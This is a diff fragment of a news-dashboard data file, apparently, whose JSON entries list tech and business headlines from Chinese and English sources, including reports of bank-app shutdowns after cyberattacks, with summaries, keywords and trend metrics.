+     "id": "de8fbb94bf2c",
      "keywords_zh": [
-      "科技 / 互联网"
+      "谷歌"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:f542b1c6ff84",
+     "topic_id": "story:de8fbb94bf2c",
      "cluster_size": 1,
      "sources": [
       "白鲸出海"
@@ -16608,17 +17330,17 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "白鲸出海",
-       "title": "巴西站达人佣金谈不下来，是继续加钱还是改达人结构？",
-       "url": "https://www.baijing.cn/question/639563"
+       "title": "巴西买量CPA从0.9美元涨到1.6美元，渠道该怎么调？",
+       "url": "https://www.baijing.cn/question/639570"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       4
+       13
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -16633,25 +17355,790 @@ window.DATA = {
      }
     },
     {
-     "title": "通用大模型吞噬一切，这次轮到世界模型了",
-     "url": "https://www.huxiu.com/article/4915202.html",
-     "time": "12-21 10:11",
-     "ts": 1797819069,
-     "summary": "本文来自微信公众号： 字母AI ，作者：袁心玥世界模型还没有等来它的时代，但通用大模型已经开始向物理世界伸手了。过去一个多月，OpenAI披露了两项与物理工程有关的合作：在与马自达的合作中，GPT调用工程软件，参与汽车零件的设计和碰撞仿真；在与AMD的合作中，模型提出的部分芯片设计修改已经被纳入送去制造的设计文件。另一边，Anthropic让Claude设计了三款电子设备，合作厂商根据它的设计制造并组装了原型，三款设备都成功运行。12月16日，Anthropic又宣布与Arm",
-     "source": "虎嗅",
+     "title": "王自如披露“顺丰同城急送订单遭掉包”后续：物品已全部找回，事件最终以警方调查结论为准",
+     "url": "https://www.ithome.com/1/044/991.htm",
+     "time": "12-21 12:57",
+     "ts": 1797829030,
+     "summary": "IT之家 12 月 21 日消息，针对此前通过同城急送寄出的相机、手机等物品未送达一事，博主王自如于昨日（12 月 20 日）在微博更新进展称，丢失的物品已全部取回。王自如表示，他于 12 月 20 日下午返回深圳后，与顺丰同城相关负责人当面沟通，提出了此前的疑问。顺丰方面向其出示了系统内部记录及完整业务链路信息，后续顺丰同城将向公安机关提交相关证据及完整业务链路信息，配合警方调查取证。他同时表示，事件最终将以警方正式调查结论为准，待结果公布后会进一步说明情况。参考IT之家先",
+     "source": "IT之家",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "ee65048c0652",
+     "id": "3ac6ef1fe81d",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:3ac6ef1fe81d",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "王自如披露“顺丰同城急送订单遭掉包”后续：物品已全部找回，事件最终以警方调查结论为准",
+       "url": "https://www.ithome.com/1/044/991.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       14
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "修漏洞速度跑不过黑客：日本金融科技系统商 SBI Neo Banking 系统遭非法访问，13 家合作银行紧急关停 App",
+     "url": "https://www.ithome.com/1/044/990.htm",
+     "time": "12-21 12:50",
+     "ts": 1797828634,
+     "summary": "IT之家 12 月 21 日消息，日本金融科技系统商 SBI Neo Banking Systems 发布通报，称旗下金融机构专用银行系统遭黑客非法访问，其已在 12 月 18 日 8 时全面暂停了其服务覆盖的 13 家银行的手机银行应用，包括山口银行、红叶银行、北九州银行、爱媛银行、宫崎银行、南都银行等 App 受影响，截至今天（12 月 21 日），相关应用仍处于停运状态。据 SBI Neo Banking Systems 披露，旗下手机银行 App 遭到非法访问的原因，",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "37f19896bb57",
+     "keywords_zh": [
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:37f19896bb57",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "修漏洞速度跑不过黑客：日本金融科技系统商 SBI Neo Banking 系统遭非法访问，13 家合作银行紧急关停 App",
+       "url": "https://www.ithome.com/1/044/990.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       15
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Sources: Nvidia told customers to drop Chinese execs and investors to lower their profile; Jay Puri likened Nvidia to a gun maker, not liable for where chips go (Wall Street Journal)",
+     "url": "https://www.techmeme.com/261220/p30",
+     "time": "12-21 12:40",
+     "ts": 1797828001,
+     "summary": "Wall Street Journal: Sources: Nvidia told customers to drop Chinese execs and investors to lower their profile; Jay Puri likened Nvidia to a gun maker, not liable for where chips go&nbsp; &mdash;&nbsp; The Southeast Asia market was just so-",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "0e80a4105735",
+     "keywords_zh": [
+      "英伟达"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0e80a4105735",
+     "cluster_size": 1,
+     "sources": [
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "Sources: Nvidia told customers to drop Chinese execs and investors to lower their profile; Jay Puri likened Nvidia to a gun maker, not liable for where chips go (Wall Street Journal)",
+       "url": "https://www.techmeme.com/261220/p30"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       16
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "巴基斯坦 Daraz 店铺只有2个运营，大促备货和上新节奏怎么排？",
+     "url": "https://www.baijing.cn/question/639569",
+     "time": "12-21 12:36",
+     "ts": 1797827784,
+     "summary": "我们在巴基斯坦 Daraz 做手机配件，起量中，月销约 30 万卢比，团队 2 个运营、1 个兼职客服。3 月 Daraz 大促前两周，上新从每周 20 个 SKU 掉到 5 个，主图审核平均等 3 天，库存同步还漏了 2 款导致断货。现在用 Daraz 卖家后台和 Excel 排期，试过把上新拆到每天固定 1 小时，但客服消息一多就挤掉。卡在人力只够顾一头：优先保大促备货还是保日常上新节奏？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "aa3acfab80a3",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:aa3acfab80a3",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "巴基斯坦 Daraz 店铺只有2个运营，大促备货和上新节奏怎么排？",
+       "url": "https://www.baijing.cn/question/639569"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       17
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "消息称高通第七代骁龙 8 超级至尊版放弃支持 LPDDR6，内存带宽退回两代前水平",
+     "url": "https://www.ithome.com/1/044/987.htm",
+     "time": "12-21 12:32",
+     "ts": 1797827549,
+     "summary": "IT之家 12 月 21 日消息，据 Notebookcheck 当地时间 12 月 21 日独家报道，高通下一代旗舰骁龙芯片并未采用苹果 A20 Pro 提升内存带宽的方案，而其在内存规格方面唯一的升级，也可能暂时派不上用场。消息显示，高通代号为 SM8A75 的芯片预计将以第七代骁龙 8 超级至尊版（Snapdragon 8 Elite Extreme Gen 7）的名称发布。该芯片将采用 64 位 LPDDR5X 内存接口，配备四个 16 位内存通道，最高支持 32GB",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "fcaa7c16e872",
+     "keywords_zh": [
+      "苹果",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:c72061f88a63",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "消息称高通第七代骁龙 8 超级至尊版放弃支持 LPDDR6，内存带宽退回两代前水平",
+       "url": "https://www.ithome.com/1/044/987.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       66,
+       17,
+       8,
+       74,
+       11,
+       18,
+       9,
+       18
+      ],
+      "observations": 22,
+      "first_seen": 1796126522
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 4,
+      "languages": [
+       "en",
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 18
+     }
+    },
+    {
+     "title": "Singapore says it has found a legal basis for further action against Megaspeed and will appoint an inspector with broad powers to probe it and related companies (Fabian Koh/Channel NewsAsia)",
+     "url": "https://www.techmeme.com/261220/p29",
+     "time": "12-21 12:15",
+     "ts": 1797826548,
+     "summary": "Fabian Koh / Channel NewsAsia: Singapore says it has found a legal basis for further action against Megaspeed and will appoint an inspector with broad powers to probe it and related companies&nbsp; &mdash;&nbsp; The senior minister says Sin",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "a7b1d24a51bc",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:a7b1d24a51bc",
+     "cluster_size": 1,
+     "sources": [
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "Singapore says it has found a legal basis for further action against Megaspeed and will appoint an inspector with broad powers to probe it and related companies (Fabian Koh/Channel NewsAsia)",
+       "url": "https://www.techmeme.com/261220/p29"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       19
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Temu 美国半托管备货：退货率超15%还要按预测压货吗？",
+     "url": "https://www.baijing.cn/question/639568",
+     "time": "12-21 12:10",
+     "ts": 1797826243,
+     "summary": "做家居收纳，Temu 美国半托管，团队12人，月备货预算约35万。上线三个月，平台推的旺季备货建议是预测销量的1.5倍，结果备了2800件，实际卖出1900件，退货率16%，其中大件收纳柜因尺寸不符退回近300件，只能降价清仓。试过按周小批量补货，但半托管要求48小时发货，断货两天权重就掉。现在卡在：平台给的选品建议和实际退货结构对不上，该按预测压货保时效，还是宁可断货也要收紧SKU？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "d88d21b59e32",
+     "keywords_zh": [
+      "降价"
+     ],
+     "event_type": "降价",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:d88d21b59e32",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "Temu 美国半托管备货：退货率超15%还要按预测压货吗？",
+       "url": "https://www.baijing.cn/question/639568"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       20
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Sources: Tencent-backed Chinese digital healthcare platform WeDoctor is considering reviving its Hong Kong IPO plans for H2 2027, potentially raising up to $1B (Zoe SL Chan/South China Morning Post)",
+     "url": "https://www.techmeme.com/261220/p28",
+     "time": "12-21 11:55",
+     "ts": 1797825301,
+     "summary": "Zoe SL Chan / South China Morning Post: Sources: Tencent-backed Chinese digital healthcare platform WeDoctor is considering reviving its Hong Kong IPO plans for H2 2027, potentially raising up to $1B&nbsp; &mdash;&nbsp; WeDoctor, a digital ",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "b397f4043b53",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:b397f4043b53",
+     "cluster_size": 1,
+     "sources": [
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "Sources: Tencent-backed Chinese digital healthcare platform WeDoctor is considering reviving its Hong Kong IPO plans for H2 2027, potentially raising up to $1B (Zoe SL Chan/South China Morning Post)",
+       "url": "https://www.techmeme.com/261220/p28"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       21
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "消费税大变局",
+     "url": "https://www.tmtpost.com/8247657.html",
+     "time": "12-21 11:54",
+     "ts": 1797825283,
+     "summary": "结合美国、日本经验看，本轮消费税改的影响与传导路径。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "95d7e143cc67",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:95d7e143cc67",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "消费税大变局",
+       "url": "https://www.tmtpost.com/8247657.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       22
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "4000张票1秒被抢空，董宇辉要开跨年晚会",
+     "url": "https://www.tmtpost.com/8247723.html",
+     "time": "12-21 11:50",
+     "ts": 1797825035,
+     "summary": "商业的长期主义，不在于注册了几家公司、开了几个账号，而在于董宇辉不出镜的日子里，有多少生意仍然能自己跑起来。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "b5a6d7c68fa2",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:b5a6d7c68fa2",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "4000张票1秒被抢空，董宇辉要开跨年晚会",
+       "url": "https://www.tmtpost.com/8247723.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       23
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "谷歌和OpenAI，抢的是还没读的那封邮件",
+     "url": "https://www.tmtpost.com/8247716.html",
+     "time": "12-21 11:50",
+     "ts": 1797825029,
+     "summary": "谷歌手里有原件，ChatGPT手里可能有前因后果。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "52cf1049d717",
+     "keywords_zh": [
+      "谷歌"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:52cf1049d717",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "谷歌和OpenAI，抢的是还没读的那封邮件",
+       "url": "https://www.tmtpost.com/8247716.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       24
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "奶茶二手设备回收商章鱼哥：我不想再被叫“收尸人”",
+     "url": "https://www.tmtpost.com/8247692.html",
+     "time": "12-21 11:45",
+     "ts": 1797824722,
+     "summary": "“收破烂”也越来越不好干了。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "2cdf5a230c79",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:2cdf5a230c79",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "奶茶二手设备回收商章鱼哥：我不想再被叫“收尸人”",
+       "url": "https://www.tmtpost.com/8247692.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       25
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "德国海外仓退货处理慢，回款周期被拖到45天该怎么优化？",
+     "url": "https://www.baijing.cn/question/639567",
+     "time": "12-21 11:44",
+     "ts": 1797824675,
+     "summary": "做德国站家居小件，刚起量阶段，月均退货约320单，用第三方德国海外仓处理退货，但质检入库平均要7天，退款回款周期被拖到45天左右，明显比法国站慢。已经试过提前把退货标签和预检流程交给海外仓、也在优化退货原因分类，但卡在二次质检和退款审批的衔接上。从支付与物流履约角度，这个环节该先压质检时效还是先改退款触发规则？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "da8c6b37dbce",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:da8c6b37dbce",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "德国海外仓退货处理慢，回款周期被拖到45天该怎么优化？",
+       "url": "https://www.baijing.cn/question/639567"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       26
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "AI Clearing, which uses AI to track construction on energy and infrastructure projects by analyzing drone imagery and job site data, raised a $32M Series B (Katie Fehrenbacher/Axios)",
+     "url": "https://www.techmeme.com/261220/p27",
+     "time": "12-21 11:40",
+     "ts": 1797824401,
+     "summary": "Katie Fehrenbacher / Axios: AI Clearing, which uses AI to track construction on energy and infrastructure projects by analyzing drone imagery and job site data, raised a $32M Series B&nbsp; &mdash;&nbsp; AI Clearing, which uses AI to track ",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "ade41f5535c0",
      "keywords_zh": [
       "人工智能"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:ee65048c0652",
+     "topic_id": "story:ade41f5535c0",
      "cluster_size": 1,
      "sources": [
-      "虎嗅"
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "AI Clearing, which uses AI to track construction on energy and infrastructure projects by analyzing drone imagery and job site data, raised a $32M Series B (Katie Fehrenbacher/Axios)",
+       "url": "https://www.techmeme.com/261220/p27"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       27
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "一起盘算盘算，2026 到底哪家盘划算？",
+     "url": "https://sspai.com/post/121117",
+     "time": "12-21 11:30",
+     "ts": 1797823800,
+     "summary": "今天花出去的 1 块钱，在谁家买更实在、谁家又能玩出不同的花样？查看全文",
+     "source": "少数派",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "db060271d733",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:db060271d733",
+     "cluster_size": 1,
+     "sources": [
+      "少数派"
      ],
      "languages": [
       "zh"
@@ -16661,18 +18148,18 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "虎嗅",
-       "title": "通用大模型吞噬一切，这次轮到世界模型了",
-       "url": "https://www.huxiu.com/article/4915202.html"
+       "source": "少数派",
+       "title": "一起盘算盘算，2026 到底哪家盘划算？",
+       "url": "https://sspai.com/post/121117"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       5
+       28
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -16687,27 +18174,133 @@ window.DATA = {
      }
     },
     {
-     "title": "“不务正业”曾毓群：电池之外又造了一个千亿帝国",
-     "url": "https://www.huxiu.com/article/4915190.html",
-     "time": "12-21 10:10",
-     "ts": 1797819038,
-     "summary": "本文来自微信公众号： 华夏能源网 ，作者：www.hxny.com，编辑：|韩成功进入12月，“宁王”在AI及机器人领域接连出手。华夏能源网获悉，近日，深圳芯智思科技有限公司成立，经营范围涉及人工智能基础软件开发、云计算装备技术服务等，宁德时代（SZ：300750，HK：03750）旗下问鼎投资持股49%。此外，柔性薄膜传感器企业苏州灵动佳芯科技有限公司最近宣布完成超亿元融资，由宁德时代与元禾璞华联合领投。其产品既能给人形机器人做触觉“电子皮肤”，也能用于锂电池安全监测。而这",
-     "source": "虎嗅",
+     "title": "Multiple Bangladeshi banks suspend digital services to address cyberattack risks",
+     "url": "https://www.tbsnews.net/economy/banking/multiple-banks-suspend-digital-services-address-cyberattack-risks-1638661",
+     "time": "12-21 11:14",
+     "ts": 1797822884,
+     "summary": "Article URL: https://www.tbsnews.net/economy/banking/multiple-banks-suspend-digital-services-address-cyberattack-risks-1638661 Comments URL: https://news.ycombinator.com/item?id=50984976 Points: 54 # Comments: 41",
+     "source": "Hacker News",
      "agenda_layer": "media",
-     "language": "zh",
-     "id": "d4fbabc6673c",
+     "language": "en",
+     "id": "3bc1d03ee32a",
      "keywords_zh": [
-      "人工智能",
-      "云计算",
-      "机器人"
+      "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:d4fbabc6673c",
+     "topic_id": "story:3bc1d03ee32a",
      "cluster_size": 1,
      "sources": [
-      "虎嗅"
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "Multiple Bangladeshi banks suspend digital services to address cyberattack risks",
+       "url": "https://www.tbsnews.net/economy/banking/multiple-banks-suspend-digital-services-address-cyberattack-risks-1638661"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       29
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Anthropic designed Rattle to prevent ML research",
+     "url": "https://twitter.com/macintogdev/status/2134722652149358923",
+     "time": "12-21 11:09",
+     "ts": 1797822548,
+     "summary": "Article URL: https://twitter.com/macintogdev/status/2134722652149358923 Comments URL: https://news.ycombinator.com/item?id=50984921 Points: 138 # Comments: 49",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "d46604ef5e3a",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:d46604ef5e3a",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "Anthropic designed Rattle to prevent ML research",
+       "url": "https://twitter.com/macintogdev/status/2134722652149358923"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       30
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "字节腾讯阿里重启烧钱大战：AI办公投放每月狂砸两亿",
+     "url": "https://www.tmtpost.com/8247609.html",
+     "time": "12-21 11:08",
+     "ts": 1797822480,
+     "summary": "大厂烧钱战场从C端换到AI办公。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "71d72569aafd",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:71d72569aafd",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
      ],
      "languages": [
       "zh"
@@ -16717,31 +18310,137 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "虎嗅",
-       "title": "“不务正业”曾毓群：电池之外又造了一个千亿帝国",
-       "url": "https://www.huxiu.com/article/4915190.html"
+       "source": "钛媒体",
+       "title": "字节腾讯阿里重启烧钱大战：AI办公投放每月狂砸两亿",
+       "url": "https://www.tmtpost.com/8247609.html"
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "new",
       "points": [
-       27,
-       46,
-       6
+       31
       ],
-      "observations": 3,
-      "first_seen": 1797759993
+      "observations": 1,
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 2,
+      "source_count": 1,
       "languages": [
        "zh"
       ],
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 3
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "前三季度扣非净利超558亿元，黄金、铜价下跌致紫金矿业市值年内蒸发近5000亿",
+     "url": "https://www.tmtpost.com/8247465.html",
+     "time": "12-21 11:01",
+     "ts": 1797822060,
+     "summary": "前掌舵人陈景河离任后持股市值超20亿元。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "4e283d97360c",
+     "keywords_zh": [
+      "黄金"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:4e283d97360c",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "前三季度扣非净利超558亿元，黄金、铜价下跌致紫金矿业市值年内蒸发近5000亿",
+       "url": "https://www.tmtpost.com/8247465.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       32
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "MIT IAP 2027",
+     "url": "https://www.eecs.mit.edu/academics/iap-offerings/iap-2027",
+     "time": "12-21 10:36",
+     "ts": 1797820561,
